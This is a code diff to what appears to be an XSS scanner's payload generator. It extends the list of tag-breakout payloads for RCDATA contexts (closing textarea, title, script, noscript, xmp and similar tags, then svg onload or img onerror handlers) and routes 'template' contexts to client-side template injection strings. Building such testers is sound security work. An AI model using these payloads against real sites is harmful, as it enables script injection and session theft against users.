@@ -81,7 +81,11 @@ def _payloads_for(context: str, m: str) -> list[str]:
         "javascript:%s" % a2,
     ]
     comment = ["--><svg onload=%s>" % a, "--!><img src=x onerror=%s>" % a]
-    rcdata = ["</textarea><svg onload=%s>" % a, "</title><img src=x onerror=%s>" % a]
+    rcdata = ["</textarea><svg onload=%s>" % a, "</title><img src=x onerror=%s>" % a,
+              "</title><svg onload=%s>" % a, "</script><svg onload=%s>" % a,
+              "</noscript><svg onload=%s>" % a, "</xmp><svg onload=%s>" % a,
+              "</noembed><svg onload=%s>" % a, "</noframes><svg onload=%s>" % a,
+              "</textarea><img src=x onerror=%s>" % a]
     style = ["</style><svg onload=%s>" % a, "</style><script>%s</script>" % a]
     csti = [
         "{{constructor.constructor('%s')()}}" % a2,
@@ -101,8 +105,10 @@ def _payloads_for(context: str, m: str) -> list[str]:
         "rcdata": rcdata,
         "style": style,
         "csti": csti,
+        "template": csti,
     }
-    if context and context not in table and "csti" in context.lower():
+    if context and context not in table and ("csti" in context.lower()
+                                             or "template" in context.lower()):
         return csti
     return table.get(context, html)
 
